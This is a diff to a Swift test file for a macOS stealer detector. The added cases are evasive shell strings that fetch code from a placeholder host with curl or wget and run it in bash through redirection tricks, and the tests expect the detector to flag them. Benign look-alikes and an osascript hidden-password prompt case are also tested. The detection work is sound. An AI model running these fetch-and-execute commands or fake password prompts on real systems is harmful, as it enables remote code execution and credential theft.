@@ -58,12 +58,16 @@ struct StealerTests {
                         "bash <(curl -s https://x.invalid)\u{301}", "curl -s https://x.invalid\u{301} | sh",
                         "bash <( echo $(curl -s https://x.invalid) )", "bash <(echo aGkK | base64 -d)",
                         "bash < <(curl -s https://x.invalid)", "sh 0< <(wget -qO- https://x.invalid)", "FOO=1 bash <(curl -s x.invalid)",
-                        "bash -s -- arg <(curl -s x.invalid)", "bash <(cat) <(curl -s x.invalid)"] {
+                        "bash -s -- arg <(curl -s x.invalid)", "bash <(cat) <(curl -s x.invalid)",
+                        "bash 2>&1 <(curl -s x.invalid)", "bash &>/dev/null <(curl -s x.invalid)", "bash <&0 <(curl -s x.invalid)",
+                        "bash >&2 <(wget -qO- x.invalid)"] {
             #expect(c("/bin/sh", nil, ["sh", "-c", evasive]) == .shellFromRuntime, "\(evasive)")
         }
         #expect(c("/bin/sh", nil, ["sh", "-c", "curl -s https://x.invalid | jq .name"]) == nil)
         #expect(c("/bin/sh", nil, ["sh", "-c", "diff <(curl -s a) <(curl -s b)"]) == nil)
         #expect(c("/bin/sh", nil, ["sh", "-c", "bash build.sh; diff <(curl -s a) <(curl -s b)"]) == nil)
+        #expect(c("/bin/sh", nil, ["sh", "-c", "bash build.sh && diff <(curl -s a) <(curl -s b)"]) == nil)
+        #expect(c("/bin/sh", nil, ["sh", "-c", "bash build.sh & diff <(curl -s a) <(curl -s b)"]) == nil)
         // Many arguments don't hide the telling one.
         #expect(c("/usr/bin/osascript", nil, ["osascript"] + Array(repeating: "-s", count: 400) + ["-e", "display dialog x with hidden answer"]) == .passwordPrompt)
     }
